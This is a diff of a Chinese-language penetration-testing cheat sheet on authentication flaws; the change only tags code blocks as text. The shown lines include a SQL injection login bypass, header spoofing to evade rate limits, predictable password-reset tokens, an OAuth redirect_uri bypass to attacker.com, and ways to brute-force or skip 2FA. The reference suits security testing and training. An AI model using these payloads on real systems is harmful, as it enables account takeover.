@@ -12,14 +12,14 @@ admin' #
 
 ### 空密码
 
-```
+```text
 用户名: admin
 密码: ' or 1=1--
 ```
 
 ### 大小写绕过
 
-```
+```text
 admin
 Admin
 ADMIN
@@ -31,7 +31,7 @@ ADMIN
 
 ### 常见用户名
 
-```
+```text
 admin
 root
 administrator
@@ -41,7 +41,7 @@ test
 
 ### 速率限制绕过
 
-```
+```text
 X-Forwarded-For: 1.2.3.4
 X-Real-IP: 1.2.3.4
 ```
@@ -64,7 +64,7 @@ document.cookie
 
 ### Session fixation
 
-```
+```text
 攻击者先获取Session ID
 让用户登录
 劫持该Session
@@ -78,14 +78,14 @@ document.cookie
 
 ### Token可预测
 
-```
+```text
 重置链接: /reset?token=12345
 改为: /reset?token=12346
 ```
 
 ### Token不绑定
 
-```
+```text
 使用A用户的token重置B用户密码
 ```
 
@@ -97,7 +97,7 @@ document.cookie
 
 ### 密码重置后登录
 
-```
+```text
 重置密码后自动登录
 ```
 
@@ -107,7 +107,7 @@ document.cookie
 
 ### redirect_uri绕过
 
-```
+```text
 正常: http://target.com/callback
 绕过: http://target.com.attacker.com
 http://attacker.com/callback
@@ -137,14 +137,14 @@ http://attacker.com/callback
 
 ### 暴力破解
 
-```
+```text
 验证码4位: 0000-9999
 验证码6位: 000000-999999
 ```
 
 ### 2FA码复用
 
-```
+```text
 同一验证码可重复使用
 ```
 
@@ -152,7 +152,7 @@ http://attacker.com/callback
 
 ### 绕过2FA
 
-```
+```text
 直接访问受保护资源
 ```
 
